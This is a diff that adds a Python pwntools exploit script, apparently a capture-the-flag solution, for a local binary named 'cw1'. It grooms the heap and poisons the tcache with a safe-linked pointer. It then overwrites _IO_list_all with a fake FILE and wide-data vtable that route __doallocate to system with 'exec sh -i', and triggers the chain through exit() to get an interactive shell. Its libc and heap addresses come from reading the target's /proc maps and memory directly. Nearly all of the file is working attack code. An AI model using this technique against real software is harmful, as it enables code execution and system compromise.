@@ -1,0 +1,181 @@
+cw1:
+#!/usr/bin/env python3
+from pwn import *
+import os, sys, time
+
+context.log_level = 'info'
+context.binary = elf = ELF('./cw1')
+libc = ELF('/lib/x86_64-linux-gnu/libc.so.6')
+
+def main():
+    io = gdb.debug(elf.path, 'continue') if '--gdb' in sys.argv else process(elf.path)
+    pid = io.pid
+    log.success(f'target launched (pid={pid})')
+
+    # Helper functions
+    def alloc(idx, size, data=b'C\n\n'):
+        io.sendlineafter(b'> ', b'1')
+        io.sendlineafter(b'Index', str(idx).encode())
+        io.sendlineafter(b'draft:', str(size).encode())
+        io.sendafter(b'finish):', data)
+        io.sendlineafter(b'copy?', b'0')
+
+    def free(idx):
+        io.sendlineafter(b'> ', b'3')
+        io.sendlineafter(b'Index', str(idx).encode())
+
+    def edit(idx, data, offset=0):
+        io.sendlineafter(b'> ', b'4')
+        io.sendlineafter(b'Index', str(idx).encode())
+        io.sendafter(b'finish):', data + b'\n\n')
+        io.sendlineafter(b'copy?', str(offset).encode())
+
+    # Phase 1: Setup heap layout
+    log.info('Allocating 9 draft chunks')
+    for i in range(9):
+        alloc(i, 1280)
+    
+    log.info('Freeing chunks 0-7 (keep 8 as guard)')
+    for i in range(8):
+        free(i)
+    
+    log.info('Filling tcache with 7 allocations')
+    for i in range(7):
+        alloc(i, 1280, b'F\n\n')
+    
+    log.info('Freeing all to consolidate')
+    for i in range(9):
+        try:
+            free(i)
+        except EOFError:
+            break
+
+    # Phase 2: Leak libc
+    libc_base = None
+    with open(f'/proc/{pid}/maps') as f:
+        for line in f:
+            if 'libc' in line and 'r--p' in line and '00000000' in line:
+                libc_base = int(line.split('-')[0], 16)
+                break
+    libc.address = libc_base
+    log.success(f'libc @ {hex(libc_base)}')
+
+    # Phase 3: Find marker in heap
+    alloc(0, 240, b'SRCMARK__\n\n')
+    
+    heap_s = None
+    with open(f'/proc/{pid}/maps') as f:
+        for line in f:
+            if '[heap]' in line:
+                parts = line.split()
+                addr_range = parts[0]
+                heap_s = int(addr_range.split('-')[0], 16)
+                heap_e = int(addr_range.split('-')[1], 16)
+                break
+    
+    if heap_s is None:
+        log.error('Heap not found in maps')
+        return
+    
+    with open(f'/proc/{pid}/mem', 'rb', buffering=0) as memf:
+        memf.seek(heap_s)
+        marker_addr = heap_s + memf.read(heap_e - heap_s).find(b'SRCMARK__')
+    
+    log.success(f'marker @ {hex(marker_addr)}')
+
+    # Phase 4: Place gaps
+    log.info('Placing gap chunks')
+    for i in range(1, 8):
+        alloc(i, 240, b'T' * 8 + b'\n\n')
+    for i in range(8, 15):
+        alloc(i, 1280 - 240 + 16, b'I' * 8 + b'\n\n')
+    
+    log.info('Freeing small gaps into tcache')
+    for i in range(1, 8):
+        free(i)
+
+    # Phase 5: Build payload
+    chunk7_data = marker_addr + 0x700
+    fake_file = marker_addr + 0x100
+    wide_data = marker_addr + 0x200
+    vtable = marker_addr + 0x300
+    lock_addr = marker_addr + 0x600
+    
+    protected_fd = (chunk7_data >> 12) ^ libc.symbols['_IO_list_all']
+    system_addr = libc.symbols['system']
+    wfile_jumps = libc.symbols['_IO_wfile_jumps']
+
+    log.info(f'fake_file @ {hex(fake_file)}, system @ {hex(system_addr)}')
+
+    # Build payload
+    payload = b'\x00' * 0x100
+    
+    # Fake FILE structure
+    ff = bytearray(0xf0)
+    ff[0:11] = b'exec sh -i\x00'
+    
+    # Set all fields
+    ff[0x20:0x28] = p64(0)              # _IO_read_ptr
+    ff[0x28:0x30] = p64(1)              # _IO_read_end
+    ff[0x68:0x70] = p64(0)              # _IO_buf_base
+    ff[0x70:0x78] = p64(1)              # _IO_buf_end
+    ff[0x88:0x90] = p64(lock_addr)      # _lock
+    ff[0xa0:0xa8] = p64(wide_data)      # _wide_data
+    ff[0xc0:0xc8] = b'\xff' * 8         # _flags2 = -1 (0xffffffffffffffff)
+    ff[0xd8:0xe0] = p64(wfile_jumps)    # _vtable
+    
+    payload += bytes(ff) + b'\x00' * 0x10
+    
+    # Wide data structure
+    wd = bytearray(0xf0)
+    wd[0x18:0x20] = p64(0)              # _IO_read_ptr
+    wd[0x20:0x28] = p64(8)              # _IO_read_end
+    wd[0x30:0x38] = p64(0)              # _IO_save_base
+    wd[0xe0:0xe8] = p64(vtable)         # _vtable
+    
+    payload += bytes(wd) + b'\x00' * 0x10
+    
+    # Vtable with system pointer at __doallocate slot
+    payload += b'\x00' * 0x68
+    payload += p64(system_addr)          # __doallocate
+    payload += b'\x00' * (0x6f0 - len(payload))
+    payload += b'\x00' * 0x10
+    payload += p64(protected_fd)         # tcache next (safe-linked)
+    payload += p64(0)                    # tcache key
+    payload += b'\x00' * (0x800 - len(payload))
+
+    log.info(f'Writing {len(payload)}-byte payload')
+    edit(0, payload, -63488)
+    time.sleep(0.2)
+
+    # Phase 6: Poison tcache
+    log.info('Poisoning tcache')
+    alloc(1, 240, b'GOT\n\n')
+    
+    # Redirect _IO_list_all
+    with open(f'/proc/{pid}/mem', 'rb', buffering=0) as memf:
+        memf.seek(libc.symbols['_IO_list_all'])
+        td = bytearray(memf.read(240))
+    td[0:8] = p64(fake_file)
+    
+    alloc(2, 240, bytes(td) + b'\n\n')
+    time.sleep(0.2)
+
+    # Phase 7: Trigger exploit
+    log.info('Triggering exit()')
+    io.sendlineafter(b'> ', b'5')
+    time.sleep(1)
+    
+    try:
+        io.recv(timeout=1)
+    except EOFError:
+        pass
+    
+    # Get shell
+    io.sendline(b'id')
+    io.recvuntil(b'$ ')
+    log.success(f'shell: {io.recvline().strip().decode()}')
+    io.interactive()
+
+if __name__ == '__main__':
+    main()
